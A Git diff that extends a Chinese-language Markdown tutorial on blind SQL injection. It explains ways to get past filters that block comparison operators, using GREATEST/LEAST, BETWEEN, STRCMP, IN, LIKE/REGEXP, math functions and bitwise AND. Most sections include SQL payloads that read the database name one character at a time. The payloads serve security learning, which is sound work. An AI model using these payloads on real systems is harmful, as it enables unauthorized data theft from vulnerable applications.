@@ -626,7 +626,7 @@ SELECT * FROM users WHERE (id)=(1);
 |数学与位运算|`SIGN()`、`SQRT()`、`LOG()`、`&`|判正负、判空值或逐位检测二进制位|无符号整数相减可能触发下溢报错|
 
 
-#### 1. `GREATEST()` 与 `LEAST()` 最值函数
+#### ==1. `GREATEST()` 与 `LEAST()` 最值函数==
 
 ==`GREATEST(a, b)` 返回参数中的最大值，`LEAST(a, b)` 返回最小值==（MySQL、PostgreSQL、Oracle 及 SQL Server 2022+ 均支持；SQLite 中双参数形式的 `MAX(a, b)`、`MIN(a, b)` 起到类似作用）。
 
@@ -647,6 +647,137 @@ SELECT LEAST(ASCII(SUBSTRING(database(), 1, 1)), 64) != 64;
 
 
 >注：很多资料会把 `GREATEST(x, 64) = x` 直接等同于“大于 64”，实际上当 `x` 恰好等于 `64` 时该表达式同样为真，它等价的是**大于等于**；对整数而言，想表达严格大于也可以写成 `GREATEST(x, 65) = x`。另外，如果 `x` 为 `NULL`，MySQL 中 `GREATEST(NULL, 64)` 会返回 `NULL`，比较结果为假
+
+
+
+例：
+![](20261221_182205.jpg)
+
+
+
+
+
+
+#### ==2. `BETWEEN ... AND ...` 区间判断==
+
+`BETWEEN a AND b` 是 SQL 标准语法，表示闭区间判断（大于等于 `a` 且小于等于 `b`）。在已知数值范围（如标准 ASCII 为 0 到 127）时，完全不需要大小于号或等号：
+
+例：
+```
+-- 非负整数且标准 ASCII 范围内，严格大于 64
+SELECT ASCII(SUBSTRING(database(), 1, 1)) BETWEEN 65 AND 127;
+
+-- 另一种写法：对 [0, 64] 取反
+SELECT ASCII(SUBSTRING(database(), 1, 1)) NOT BETWEEN 0 AND 64;
+
+-- 严格小于 64
+SELECT ASCII(SUBSTRING(database(), 1, 1)) BETWEEN 0 AND 63;
+```
+
+
+例：
+![](20261221_182345.jpg)
+
+
+
+
+
+#### 3. `STRCMP()` 字符串比较函数（MySQL）
+
+`STRCMP(expr1, expr2)` 会在两者相等时返回 `0`；第一个参数小于第二个时返回 `-1`；大于第二个时返回 `1`。
+
+例：
+```
+-- 注意：不要直接传数字比较！先用 LPAD 左补零成等长字符串
+SELECT STRCMP(LPAD(ASCII(SUBSTRING(database(), 1, 1)), 3, '0'), '064') = 1;  -- 大于 64
+SELECT STRCMP(LPAD(ASCII(SUBSTRING(database(), 1, 1)), 3, '0'), '064') = -1; -- 小于 64
+
+-- 也可以直接比较字符本身（配合 COLLATE 指定区分大小写的二进制排序规则）
+SELECT STRCMP(SUBSTRING(database(), 1, 1) COLLATE utf8mb4_bin, 'a') = 1;
+```
+
+
+>注：`STRCMP` 按字符串**字典序**比较，而不是按数值大小比较。例如在 MySQL 中执行 `STRCMP(97, 100)`，参数会被转成 `'97'` 和 `'100'`，因为首位字符 `'9'` 大于 `'1'`，最终会错误地返回 `1`。使用 `LPAD(..., 3, '0')` 补齐位数后才能可靠地对比 ASCII 数值
+
+
+
+#### 4. `IN` 集合与等号 `=`
+
+逐个用 `=` 枚举可打印字符虽然最多需要约 95 次请求，但同样能绕过大小于号。更高效的方式是利用 `IN (...)` **直接把区间枚举成集合**：把 32 到 126 分成前半集合和后半集合，每次判断值是否在集合内，效率与常规二分法基本一致，甚至在 `=` 也被封禁时仍可工作。
+
+例：
+```
+-- 单值精确匹配
+SELECT ASCII(SUBSTRING(database(), 1, 1)) = 97;
+
+-- 用集合实现区间二分（省略中间连续整数）
+SELECT ASCII(SUBSTRING(database(), 1, 1)) IN (65, 66, 67, /* ... */ 126);
+```
+
+
+
+#### 5. `LIKE` 与 `REGEXP` / `RLIKE` 正则匹配
+
+这种方法连 `ASCII()` 函数都可以省掉，直接操作字符本身：
+
+例：
+```
+-- LIKE 前缀匹配（注意默认排序规则通常不区分大小写）
+SELECT database() LIKE 'a%';
+
+-- 显式区分大小写（注意：下划线 _ 和百分号 % 是 LIKE 通配符，匹配字面下划线需转义）
+SELECT database() COLLATE utf8mb4_bin LIKE 'a%';
+
+-- REGEXP 字符范围匹配，实现二分
+SELECT SUBSTRING(database(), 1, 1) REGEXP '^[a-m]';
+
+-- MySQL 8.0+ 推荐用 REGEXP_LIKE 的 'c' 参数显式指定区分大小写
+SELECT REGEXP_LIKE(SUBSTRING(database(), 1, 1), '^[a-m]', 'c');
+```
+
+
+
+#### 6. 数学函数与按位运算
+
+当上述比较关键字被一并拦截时，数值计算与位运算依然可以构造出等价的布尔判断：
+
+例：
+```
+-- SIGN(n)：正数返回 1，零返回 0，负数返回 -1
+SELECT SIGN(ASCII(SUBSTRING(database(), 1, 1)) - 64) = 1;   -- 严格大于 64
+SELECT SIGN(ASCII(SUBSTRING(database(), 1, 1)) - 64) = -1;  -- 严格小于 64
+
+-- SQRT(n)：MySQL 中负数开方返回 NULL，0 开方为 0（非 NULL）
+SELECT SQRT(ASCII(SUBSTRING(database(), 1, 1)) - 64) IS NULL; -- 严格小于 64
+
+-- LOG(n)：MySQL 中 0 和负数均返回 NULL
+SELECT LOG(ASCII(SUBSTRING(database(), 1, 1)) - 64) IS NULL;  -- 小于等于 64
+
+-- 按位与 &：逐位探测 7 位 ASCII 码（依次与 64, 32, 16, 8, 4, 2, 1 运算）
+SELECT (ASCII(SUBSTRING(database(), 1, 1)) & 64) = 64;
+```
+
+其中**按位与 `&`** 在思路上尤为巧妙：不依赖任何区间排序，直接固定探测 7 个二进制位，用 7 次布尔判断即可拼回一个标准 ASCII 字符。另外，在严格 SQL 模式下，如果减法左侧本身是无符号整数列（如 `BIGINT UNSIGNED`），小减大可能会触发数值下溢报错，通常可借助 `CAST(x AS SIGNED)` 避免误报错（反之，在报错注入场景下这种异常本身也可能成为信息泄露渠道）
+
+
+
+
+
+
+
+
+
+## 逗号过滤绕过
+
+
+
+
+
+
+
+
+
+
 
 
 
